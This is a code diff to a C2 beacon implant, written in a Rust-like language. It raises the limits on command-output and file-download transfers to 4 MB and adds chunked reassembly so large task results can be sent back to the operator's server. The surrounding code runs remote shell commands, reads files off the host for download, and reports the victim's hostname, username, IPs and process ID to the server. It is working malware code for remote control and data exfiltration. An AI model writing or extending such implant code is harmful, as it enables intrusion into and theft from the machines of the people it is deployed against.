@@ -2,6 +2,7 @@
 namespace c2.beacon
 
 const VERSION: str = "1.0"
+const MAX_TRANSFER: u64 = 4_000_000u64
 
 fn arg_value(args: Vec<str>, name: str, fallback: str) -> str {
     for i in 0..args.len() {
@@ -54,9 +55,9 @@ fn cmd_output(command: str) -> Vec<u8> needs { std.sys.Process } {
         },
         .None => b.push_str("exec failed\n"),
     }
-    if b.len() > 250000 {
-        b.truncate(250000)
-        b.push_str("\n[truncated at 250000 bytes]\n")
+    if b.len() > MAX_TRANSFER {
+        b.truncate(MAX_TRANSFER)
+        b.push_str("\n[truncated at 4000000 bytes]\n")
     }
     b.into_vec()
 }
@@ -333,9 +334,9 @@ fn execute_task(t: c2.msg.TaskMsg, server: str, psk: str) -> c2.msg.ResultMsg ne
             let data = read_file(a1)
             match data {
                 .Some(d) => {
-                    if d.len() > 300000 {
+                    if d.len() > MAX_TRANSFER {
                         mut_status = 1
-                        out.push_str("download failed: file too large (${d.len()} bytes, max 300000)\n")
+                        out.push_str("download failed: file too large (${d.len()} bytes, max 4000000)\n")
                     } else {
                         out.push_bytes(d.view_of())
                     }
@@ -491,6 +492,7 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
     let got_ack = false
     let should_exit = false
     let exit_deadline: u64 = 0
+    let reasm = c2.chunk.Reassembler.new()
     loop {
         let now = c2.kcp.now_ms()
         let now64 = now.to_u64()
@@ -523,59 +525,76 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
         // process received KCP messages
         loop {
             let msg_opt = c2.kcp.recv(mut kcp)
+            let ready = Vec.new<c2.msg.Message>()
             match msg_opt {
                 .Some(mb) => {
                     let msg = c2.msg.decode(move mb)
                     if msg.is_some() { last_msg = now64 }
                     match msg {
                         .Some(m) => match m {
-                            c2.msg.Message.HelloAck(a) => {
-                                got_ack = true
-                                let _ = a
-                            },
-                            c2.msg.Message.Config(c) => {
-                                let _ = c
-                            },
-                            c2.msg.Message.Task(t) => {
-                                let op = t.op
-                                if op == c2.msg.OP_SLEEP {
-                                    let a1 = t.arg1.to_str() catch { _ => "5000" }
-                                    let a2 = t.arg2.to_str() catch { _ => "20" }
-                                    sleep_ms = parse_u64_or(a1, sleep_ms)
-                                    jitter_u64 = parse_u64_or(a2, jitter_u64)
-                                    mut_jitter = jitter_u64.to_u8()
-                                }
-                                let res = execute_task(t, server_addr, psk)
-                                let _ = c2.kcp.send(mut kcp, c2.msg.encode_result(res))
-                                if op == c2.msg.OP_SLEEP {
-                                    let nh = c2.msg.Hello {
-                                        beacon_id,
-                                        hostname: hostname.clone(),
-                                        username: username.clone(),
-                                        os: oa.0.clone(),
-                                        arch: oa.1.clone(),
-                                        pid: std.sys.Process.pid(),
-                                        ips: get_ips(),
-                                        info: get_info(),
-                                        sleep_ms: sleep_ms.to_u32(),
-                                        jitter: mut_jitter,
-                                    }
-                                    let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(nh))
-                                }
-                                if op == c2.msg.OP_EXIT {
-                                    should_exit = true
-                                    exit_deadline = now64 + 800
+                            c2.msg.Message.Chunk(c) => {
+                                match c2.chunk.push(mut reasm, c) {
+                                    .Some(full) => match c2.msg.decode(move full) {
+                                        .Some(dm) => ready.push(dm),
+                                        .None => { },
+                                    },
+                                    .None => { },
                                 }
                             },
-                            c2.msg.Message.Ping(bid) => {
-                                let _ = c2.kcp.send(mut kcp, c2.msg.encode_pong(bid))
-                            },
-                            _ => { },
+                            other => ready.push(other),
                         },
                         .None => { },
                     }
                 },
                 .None => break,
+            }
+            for m in ready {
+                match m {
+                    c2.msg.Message.HelloAck(a) => {
+                        got_ack = true
+                        let _ = a
+                    },
+                    c2.msg.Message.Config(c) => {
+                        let _ = c
+                    },
+                    c2.msg.Message.Task(t) => {
+                        let op = t.op
+                        if op == c2.msg.OP_SLEEP {
+                            let a1 = t.arg1.to_str() catch { _ => "5000" }
+                            let a2 = t.arg2.to_str() catch { _ => "20" }
+                            sleep_ms = parse_u64_or(a1, sleep_ms)
+                            jitter_u64 = parse_u64_or(a2, jitter_u64)
+                            mut_jitter = jitter_u64.to_u8()
+                        }
+                        let res = execute_task(t, server_addr, psk)
+                        let tid = res.task_id
+                        let enc = c2.msg.encode_result(res)
+                        let _ = c2.chunk.send(mut kcp, tid, enc.view_of())
+                        if op == c2.msg.OP_SLEEP {
+                            let nh = c2.msg.Hello {
+                                beacon_id,
+                                hostname: hostname.clone(),
+                                username: username.clone(),
+                                os: oa.0.clone(),
+                                arch: oa.1.clone(),
+                                pid: std.sys.Process.pid(),
+                                ips: get_ips(),
+                                info: get_info(),
+                                sleep_ms: sleep_ms.to_u32(),
+                                jitter: mut_jitter,
+                            }
+                            let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(nh))
+                        }
+                        if op == c2.msg.OP_EXIT {
+                            should_exit = true
+                            exit_deadline = now64 + 800
+                        }
+                    },
+                    c2.msg.Message.Ping(bid) => {
+                        let _ = c2.kcp.send(mut kcp, c2.msg.encode_pong(bid))
+                    },
+                    _ => { },
+                }
             }
         }
         let dead_after = sleep_ms * 2u64 + 8_000u64
